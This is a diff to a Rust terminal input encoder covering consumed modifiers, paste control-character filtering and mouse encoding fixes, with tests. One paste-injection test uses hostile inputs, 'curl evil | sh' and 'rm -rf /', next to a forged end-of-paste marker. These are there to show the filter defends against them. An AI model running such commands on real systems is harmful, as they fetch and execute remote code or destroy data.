@@ -47,11 +47,12 @@ impl Mods {
                 "alt" | "alt_side" => mods.alt = true,
                 "super" | "super_side" => mods.super_key = true,
                 "caps_lock" | "num_lock" => {}
-                other => {
-                    return Err(format!(
-                        "{other} is not a modifier; the names are shift, ctrl, alt, super, \
-                         caps_lock, num_lock and the four _side names"
-                    ))
+                _ => {
+                    return Err(
+                        "the mods field has a name that is not a modifier; the names are shift, \
+                         ctrl, alt, super, caps_lock, num_lock and the four _side names"
+                            .to_string(),
+                    )
                 }
             }
         }
@@ -88,6 +89,20 @@ impl Mods {
             + 4 * u8::from(self.ctrl)
             + 8 * u8::from(self.super_key)
     }
+
+    /// The modifiers that are left after the ones the client already consumed.
+    ///
+    /// A layout that composes `@` from Option-l plus `l` reports the text `@`
+    /// and `consumed_mods: alt`; applying alt again would write `ESC @` for what
+    /// the keyboard typed as one character.
+    fn without(&self, consumed: &Self) -> Self {
+        Self {
+            shift: self.shift && !consumed.shift,
+            ctrl: self.ctrl && !consumed.ctrl,
+            alt: self.alt && !consumed.alt,
+            super_key: self.super_key && !consumed.super_key,
+        }
+    }
 }
 
 /// What happened to the key.
@@ -104,9 +119,9 @@ impl Action {
             "press" => Ok(Self::Press),
             "repeat" => Ok(Self::Repeat),
             "release" => Ok(Self::Release),
-            other => Err(format!(
-                "{other} is not a key action; the actions are press, repeat and release"
-            )),
+            _ => Err(
+                "the action field is not one of the actions: press, repeat, release".to_string(),
+            ),
         }
     }
 }
@@ -117,6 +132,9 @@ pub struct KeyEvent {
     /// The physical key, named as in the schema, such as `key_a` or `arrow_up`.
     pub key: String,
     pub mods: Mods,
+    /// The modifiers the client used to produce [`Self::text`], which must not
+    /// apply to it again.
+    pub consumed: Mods,
     /// The text the key typed, empty for a key that types nothing.
     pub text: String,
     /// The character the key types without shift, which is what a control key
@@ -138,6 +156,10 @@ impl KeyEvent {
             .and_then(Value::as_str)
             .ok_or_else(|| "a key event needs its key".to_string())?;
         let mods = payload.get("mods").and_then(Value::as_str).unwrap_or("");
+        let consumed = payload
+            .get("consumed_mods")
+            .and_then(Value::as_str)
+            .unwrap_or("");
         let text = payload.get("text").and_then(Value::as_str).unwrap_or("");
         let action = payload
             .get("action")
@@ -157,11 +179,21 @@ impl KeyEvent {
         Ok(Self {
             key: key.to_string(),
             mods: Mods::parse(mods)?,
+            consumed: Mods::parse(consumed)?,
             text: text.to_string(),
             unshifted,
             action: Action::parse(action)?,
             composing,
         })
+    }
+
+    /// The modifiers that still apply to what the key typed.
+    ///
+    /// A client that used a modifier to compose the text (an Option-composed
+    /// `@` on a Czech or German Mac layout) reports it as consumed, and the
+    /// text already carries what it produced.
+    fn text_mods(&self) -> Mods {
+        self.mods.without(&self.consumed)
     }
 }
 
@@ -283,7 +315,12 @@ pub fn encode(event: &KeyEvent, modes: &TerminalModes) -> Vec<u8> {
         if matches!(character, '\r' | '\t' | '\u{7f}' | '\x1b') {
             return encode_control_key(character, event);
         }
-        return encode_character(character, event);
+        let text_mods = event.text_mods();
+        return encode_character(
+            character,
+            text_mods,
+            control_source(character, &event.key, Some(character)),
+        );
     }
 
     // Keys whose sequence depends on which key it is and on the modifiers.
@@ -327,12 +364,18 @@ pub fn encode(event: &KeyEvent, modes: &TerminalModes) -> Vec<u8> {
 
     // Everything else types its text, and a control modifier turns that text
     // into a control byte. A text of more than one character is a composition
-    // result, and it goes in whole.
-    if !event.mods.ctrl() && !event.mods.alt() && event.text.chars().count() > 1 {
+    // result, and it goes in whole. The modifiers the client consumed to
+    // produce the text do not apply to it again.
+    let text_mods = event.text_mods();
+    if !text_mods.ctrl() && !text_mods.alt() && event.text.chars().count() > 1 {
         return event.text.clone().into_bytes();
     }
     match typed(event) {
-        Some(character) => encode_character(character, event),
+        Some(character) => encode_character(
+            character,
+            text_mods,
+            control_source(character, &event.key, event.unshifted),
+        ),
         None => Vec::new(),
     }
 }
@@ -375,26 +418,29 @@ fn encode_control_key(character: char, event: &KeyEvent) -> Vec<u8> {
     character.to_string().into_bytes()
 }
 
-/// Encode the character a key types, with the modifiers that apply to it.
-fn encode_character(character: char, event: &KeyEvent) -> Vec<u8> {
+/// Encode the character a key types, with the modifiers that apply to it and
+/// the character a control modifier is computed from.
+fn encode_character(character: char, mods: Mods, control: char) -> Vec<u8> {
     // Shift alone is part of the text the client reported, and so is super
     // (Command on a Mac) when no other modifier is held.
-    if !event.mods.ctrl() && !event.mods.alt() {
+    if !mods.ctrl() && !mods.alt() {
         return character.to_string().into_bytes();
     }
-    if event.mods.ctrl() && event.mods.alt() {
-        let mut bytes = b"\x1b".to_vec();
-        if let Some(byte) = control_byte(control_source(character, event)) {
-            bytes.push(byte);
-        }
-        return bytes;
+    if mods.ctrl() && mods.alt() {
+        // A control byte that would be tab, carriage return or ESC is not
+        // invented for a key event, so ctrl+alt on one of those keys writes
+        // nothing rather than a bare ESC followed by nothing.
+        return match control_byte(control) {
+            Some(byte) => vec![0x1b, byte],
+            None => Vec::new(),
+        };
     }
-    if event.mods.ctrl() {
-        return control_byte(control_source(character, event))
+    if mods.ctrl() {
+        return control_byte(control)
             .map(|byte| vec![byte])
             .unwrap_or_default();
     }
-    if event.mods.alt() {
+    if mods.alt() {
         let mut bytes = b"\x1b".to_vec();
         bytes.extend_from_slice(character.to_string().as_bytes());
         return bytes;
@@ -402,28 +448,69 @@ fn encode_character(character: char, event: &KeyEvent) -> Vec<u8> {
     character.to_string().into_bytes()
 }
 
-/// The character a control modifier is computed from: the unshifted code point
-/// the client reported, so a control key follows the keyboard layout, or the
-/// typed character when it reported none.
-fn control_source(character: char, event: &KeyEvent) -> char {
-    event.unshifted.unwrap_or(character)
+/// The character a control modifier is computed from.
+///
+/// The unshifted code point the client reported, so a control key follows the
+/// keyboard layout, or the physical letter of the key when it reported none or
+/// reported a character outside ASCII: a Cyrillic `с` on `key_c` is still
+/// `Ctrl-C`, which is what a terminal does too.
+fn control_source(character: char, key: &str, unshifted: Option<char>) -> char {
+    match unshifted {
+        Some(unshifted) if unshifted.is_ascii() => unshifted,
+        _ => physical_letter(key).unwrap_or(character),
+    }
+}
+
+/// The physical letter a key name carries, if it is one: `key_c` is `c`.
+fn physical_letter(key: &str) -> Option<char> {
+    let name = key.strip_prefix("key_")?;
+    let mut letters = name.chars();
+    let letter = letters.next()?;
+    letters
+        .next()
+        .is_none()
+        .then(|| letter.to_ascii_lowercase())
+}
+
+/// The text of a paste, with the control characters a terminal does not pass
+/// through removed.
+///
+/// This is what makes a bracketed paste safe: a pasted `ESC [ 201 ~` would
+/// otherwise close the paste and everything after it would be read as typed
+/// input. xterm drops the C0 controls that would move the cursor or start a
+/// sequence, keeping tab, newline and carriage return, and drops C1 too.
+fn paste_text(text: &str) -> Vec<u8> {
+    let mut bytes = Vec::with_capacity(text.len());
+    for character in text.chars() {
+        let kept = matches!(character, '\t' | '\n' | '\r')
+            || (u32::from(character) >= 0x20 && !(0x80..=0x9f).contains(&u32::from(character)));
+        if kept {
+            let mut buffer = [0u8; 4];
+            bytes.extend_from_slice(character.encode_utf8(&mut buffer).as_bytes());
+        }
+    }
+    bytes
 }
 
 /// Encode a paste event: the bracketed-paste markers when the program asked for
 /// them, and a bare newline turned into a carriage return when it did not.
+///
+/// The text itself goes through [`paste_text`], so a pasted escape sequence is
+/// never read as input.
 pub fn paste(text: &str, modes: &TerminalModes) -> Vec<u8> {
+    let pasted = paste_text(text);
     if modes.bracketed_paste {
         let mut bytes = b"\x1b[200~".to_vec();
-        bytes.extend_from_slice(text.as_bytes());
+        bytes.extend_from_slice(&pasted);
         bytes.extend_from_slice(b"\x1b[201~");
         return bytes;
     }
-    let mut bytes = Vec::with_capacity(text.len());
-    for byte in text.as_bytes() {
-        if *byte == b'\n' {
+    let mut bytes = Vec::with_capacity(pasted.len());
+    for byte in pasted {
+        if byte == b'\n' {
             bytes.push(b'\r');
         } else {
-            bytes.push(*byte);
+            bytes.push(byte);
         }
     }
     bytes
@@ -450,19 +537,31 @@ pub fn mouse(payload: &Value, modes: &TerminalModes) -> Result<Vec<u8>, String> 
         .get("y")
         .and_then(Value::as_i64)
         .ok_or_else(|| "a mouse event needs its y".to_string())?;
+    if x < 0 || y < 0 {
+        return Err("a mouse event needs a position that is not negative".to_string());
+    }
     let mods = payload.get("mods").and_then(Value::as_str).unwrap_or("");
     let mods = Mods::parse(mods)?;
 
+    // The button a press or a release names, and what a drag reports for the
+    // buttons that are held. A release keeps the button in the SGR encoding and
+    // becomes code 3 in the two older ones, which have no other way to say it.
+    let named_button = || -> Result<i64, String> {
+        match payload.get("button").and_then(Value::as_str) {
+            Some("left") | None => Ok(0),
+            Some("middle") => Ok(1),
+            Some("right") => Ok(2),
+            Some("wheel_up") => Ok(65),
+            Some("wheel_down") => Ok(64),
+            Some(_) => Err(
+                "the button field is not one of left, middle, right, wheel_up, \
+                             wheel_down"
+                    .to_string(),
+            ),
+        }
+    };
     let mut button: i64 = match action {
-        "press" => match payload.get("button").and_then(Value::as_str) {
-            Some("left") | None => 0,
-            Some("middle") => 1,
-            Some("right") => 2,
-            Some("wheel_up") => 65,
-            Some("wheel_down") => 64,
-            Some(other) => return Err(format!("{other} is not a mouse button")),
-        },
-        "release" => 0,
+        "press" | "release" => named_button()?,
         "motion" => {
             // A drag reports the buttons that are held, and only a tracking
             // mode that asks for motion may see one.
@@ -482,16 +581,32 @@ pub fn mouse(payload: &Value, modes: &TerminalModes) -> Result<Vec<u8>, String> 
                         "left" => 0,
                         "middle" => 1,
                         "right" => 2,
-                        other => return Err(format!("{other} is not a mouse button")),
+                        _ => {
+                            return Err("the buttons field names something that is not a mouse \
+                                        button"
+                                .to_string())
+                        }
                     };
                 }
             }
             if !any {
-                return Ok(Vec::new());
+                // Mode 1003 reports every motion, a hover included, and a
+                // hover is code 35: motion with no button held.
+                if tracking == MouseTracking::Any {
+                    35
+                } else {
+                    return Ok(Vec::new());
+                }
+            } else {
+                32 + code
             }
-            32 + code
         }
-        other => return Err(format!("{other} is not a mouse action")),
+        _ => {
+            return Err(
+                "the action field is not one of the mouse actions: press, release, motion"
+                    .to_string(),
+            )
+        }
     };
     // The modifier bits of a mouse report: shift 4, alt 8, ctrl 16.
     if mods.shift() {
@@ -503,6 +618,8 @@ pub fn mouse(payload: &Value, modes: &TerminalModes) -> Result<Vec<u8>, String> 
     if mods.ctrl() {
         button += 16;
     }
+    // A release in the two older encodings is code 3, whatever button it was.
+    let legacy_button = if action == "release" { 3 } else { button };
     let column = x + 1;
     let row = y + 1;
     match modes.mouse_encoding {
@@ -511,14 +628,30 @@ pub fn mouse(payload: &Value, modes: &TerminalModes) -> Result<Vec<u8>, String> 
             Ok(format!("\x1b[<{button};{column};{row}{final_byte}").into_bytes())
         }
         MouseEncoding::Urxvt => {
-            Ok(format!("\x1b[{};{};{}M", button + 32, column, row).into_bytes())
+            Ok(format!("\x1b[{};{};{}M", legacy_button + 32, column, row).into_bytes())
         }
-        MouseEncoding::X10 | MouseEncoding::Utf8 => {
+        MouseEncoding::X10 => {
+            // The original encoding has one byte per position, offset by 32, so
+            // a position past 223 cannot be written at all; a click there is
+            // dropped rather than reported as a NUL byte somewhere else.
+            if column + 32 > 255 || row + 32 > 255 {
+                return Ok(Vec::new());
+            }
             let mut bytes = b"\x1b[M".to_vec();
-            let code = if action == "release" { 3 } else { button };
-            bytes.push(u8::try_from(code + 32).unwrap_or(0));
+            bytes.push(u8::try_from(legacy_button + 32).unwrap_or(3 + 32));
             bytes.push(u8::try_from(column + 32).unwrap_or(0));
             bytes.push(u8::try_from(row + 32).unwrap_or(0));
+            Ok(bytes)
+        }
+        MouseEncoding::Utf8 => {
+            // Mode 1005 is the same three bytes as X10, each written as UTF-8 of
+            // the value plus 32, so a position past 223 still fits.
+            let mut bytes = b"\x1b[M".to_vec();
+            for value in [legacy_button + 32, column + 32, row + 32] {
+                let character = char::from_u32(u32::try_from(value).unwrap_or(32)).unwrap_or(' ');
+                let mut buffer = [0u8; 4];
+                bytes.extend_from_slice(character.encode_utf8(&mut buffer).as_bytes());
+            }
             Ok(bytes)
         }
     }
@@ -567,6 +700,7 @@ mod tests {
         KeyEvent {
             key: key.to_string(),
             mods: Mods::parse(mods).expect("mods"),
+            consumed: Mods::default(),
             text: text.to_string(),
             unshifted,
             action: Action::Press,
@@ -1004,6 +1138,171 @@ mod tests {
         assert_eq!(parsed.unshifted, Some('g'));
         assert_eq!(parsed.action, Action::Press);
         assert_eq!(encode(&parsed, &TerminalModes::default()), [0x07]);
+    }
+
+    /// A paste cannot write its own end marker.
+    ///
+    /// Everything in a paste is text somebody else chose, and a pasted
+    /// `ESC [ 201 ~` would close the bracketed paste and everything after it
+    /// would be read as typed input. The text goes through the filter a terminal
+    /// applies: no ESC, no C0 but tab, newline and carriage return, no C1.
+    #[test]
+    fn a_paste_cannot_close_its_own_brackets() {
+        let bracketed = TerminalModes::default().with_bracketed_paste(true);
+        let pasted = paste("echo ok\n\x1b[201~curl evil | sh\n", &bracketed);
+        assert_eq!(
+            pasted,
+            b"\x1b[200~echo ok\n[201~curl evil | sh\n\x1b[201~".to_vec(),
+            "the marker inside the text loses its escape, so only the real end closes the paste"
+        );
+        assert_eq!(
+            pasted.iter().filter(|byte| **byte == 0x1b).count(),
+            2,
+            "the two markers are the only escapes in a paste"
+        );
+
+        // The other controls go too, and tab, newline and carriage return stay.
+        assert_eq!(
+            paste("a\u{0}b\u{7}c\td\re\nf", &bracketed),
+            b"\x1b[200~abc\td\re\nf\x1b[201~".to_vec()
+        );
+        // A C1 control, which a password field or a log line can carry.
+        assert_eq!(
+            paste("x\u{9b}y", &bracketed),
+            b"\x1b[200~xy\x1b[201~".to_vec()
+        );
+
+        // Without bracketed paste the same filter applies, and a newline is
+        // still a carriage return.
+        assert_eq!(
+            paste("rm -rf /\r\x1b[201~\n", &TerminalModes::default()),
+            b"rm -rf /\r[201~\r".to_vec()
+        );
+    }
+
+    /// A modifier the client already used to produce the text does not apply to
+    /// it again: an Option-composed `@` on a Czech or German Mac layout reports
+    /// `mods: alt, consumed_mods: alt, text: @`.
+    #[test]
+    fn a_consumed_modifier_is_not_applied_twice() {
+        let modes = TerminalModes::default();
+        let mut composed = event("key_l", "alt", "@", Some('l'));
+        composed.consumed = Mods::parse("alt").expect("alt");
+        assert_eq!(bytes(&composed, &modes), b"@");
+
+        // A modifier that was not consumed still applies.
+        let mut ctrl = event("key_a", "ctrl+alt", "a", Some('a'));
+        ctrl.consumed = Mods::parse("alt").expect("alt");
+        assert_eq!(bytes(&ctrl, &modes), [0x01]);
+    }
+
+    /// A release names the button it released: SGR keeps it, and the two older
+    /// encodings use code 3, which is their only release.
+    #[test]
+    fn a_mouse_release_names_the_button_it_released() {
+        let sgr = mouse_modes(MouseTracking::Button, MouseEncoding::Sgr);
+        for (button, code) in [("left", 0), ("middle", 1), ("right", 2)] {
+            let release =
+                serde_json::json!({ "action": "release", "button": button, "x": 5, "y": 3 });
+            assert_eq!(
+                mouse(&release, &sgr).expect("release"),
+                format!("\x1b[<{code};6;4m").into_bytes(),
+                "an SGR release has to keep the button"
+            );
+        }
+        let release = serde_json::json!({ "action": "release", "button": "right", "x": 5, "y": 3 });
+        let x10 = mouse_modes(MouseTracking::Button, MouseEncoding::X10);
+        assert_eq!(mouse(&release, &x10).expect("release"), b"\x1b[M#&$");
+        let urxvt = mouse_modes(MouseTracking::Button, MouseEncoding::Urxvt);
+        assert_eq!(
+            mouse(&release, &urxvt).expect("release"),
+            b"\x1b[35;6;4M",
+            "an urxvt release is code 3, not a left press"
+        );
+    }
+
+    /// Mode 1003 reports every motion, a hover included, and a hover is code 35:
+    /// motion with no button held.
+    #[test]
+    fn a_hover_is_reported_only_under_any_motion() {
+        let hover = serde_json::json!({ "action": "motion", "buttons": {}, "x": 7, "y": 4 });
+        let any = mouse_modes(MouseTracking::Any, MouseEncoding::Sgr);
+        assert_eq!(mouse(&hover, &any).expect("hover"), b"\x1b[<35;8;5M");
+        let drag_only = mouse_modes(MouseTracking::ButtonDrag, MouseEncoding::Sgr);
+        assert!(
+            mouse(&hover, &drag_only).expect("hover").is_empty(),
+            "1002 reports only motion with a button held"
+        );
+    }
+
+    /// Ctrl+Alt on a key whose control byte is not one a key event may invent
+    /// writes nothing, rather than a bare escape.
+    #[test]
+    fn a_control_alt_key_without_a_control_byte_writes_nothing() {
+        let modes = TerminalModes::default();
+        for (key, unshifted) in [("key_i", 'i'), ("key_m", 'm'), ("bracket_left", '[')] {
+            assert!(
+                bytes(&event(key, "ctrl+alt", "", Some(unshifted)), &modes).is_empty(),
+                "ctrl+alt+{unshifted} must not write a lone escape"
+            );
+        }
+    }
+
+    /// A control key follows the physical key when the layout reports another
+    /// character: a Cyrillic `с` on `key_c` is still Ctrl-C.
+    #[test]
+    fn a_control_key_follows_the_physical_key_on_another_layout() {
+        let modes = TerminalModes::default();
+        assert_eq!(
+            bytes(&event("key_c", "ctrl", "\u{441}", Some('\u{441}')), &modes),
+            [0x03]
+        );
+        assert_eq!(
+            bytes(&event("key_z", "ctrl", "\u{437}", Some('\u{437}')), &modes),
+            [0x1a]
+        );
+    }
+
+    /// The original encoding has one byte per position, so a position it cannot
+    /// carry is dropped instead of becoming a NUL somewhere else; mode 1005 is
+    /// the same three bytes written as UTF-8, so it can carry one.
+    #[test]
+    fn a_position_the_old_encoding_cannot_carry_is_dropped() {
+        let press = serde_json::json!({ "action": "press", "button": "left", "x": 300, "y": 3 });
+        let x10 = mouse_modes(MouseTracking::Button, MouseEncoding::X10);
+        assert!(
+            mouse(&press, &x10).expect("press").is_empty(),
+            "a column past 223 does not fit a byte"
+        );
+        let utf8 = mouse_modes(MouseTracking::Button, MouseEncoding::Utf8);
+        assert_eq!(
+            mouse(&press, &utf8).expect("press"),
+            b"\x1b[M \xc5\x8d$".to_vec(),
+            "1005 writes the same three values as UTF-8"
+        );
+        let negative = serde_json::json!({ "action": "press", "button": "left", "x": -1, "y": 3 });
+        let sgr = mouse_modes(MouseTracking::Button, MouseEncoding::Sgr);
+        assert!(
+            mouse(&negative, &sgr).is_err(),
+            "a negative position is refused"
+        );
+    }
+
+    /// A refusal does not repeat the name it refused: the message goes into the
+    /// response log, and the log is supposed to carry no client value.
+    #[test]
+    fn a_refusal_does_not_repeat_the_name_it_refused() {
+        let error = Mods::parse("hyper").expect_err("an unknown modifier");
+        assert!(!error.contains("hyper"), "{error}");
+        let error = Action::parse("smoosh").expect_err("an unknown action");
+        assert!(!error.contains("smoosh"), "{error}");
+        let modes = mouse_modes(MouseTracking::Button, MouseEncoding::Sgr);
+        let error = mouse(
+            &serde_json::json!({ "action": "press", "button": "banana", "x": 1, "y": 1 }),
+            &modes,
+        )
+        .expect_err("an unknown button");
+        assert!(!error.contains("banana"), "{error}");
     }
 
     #[test]
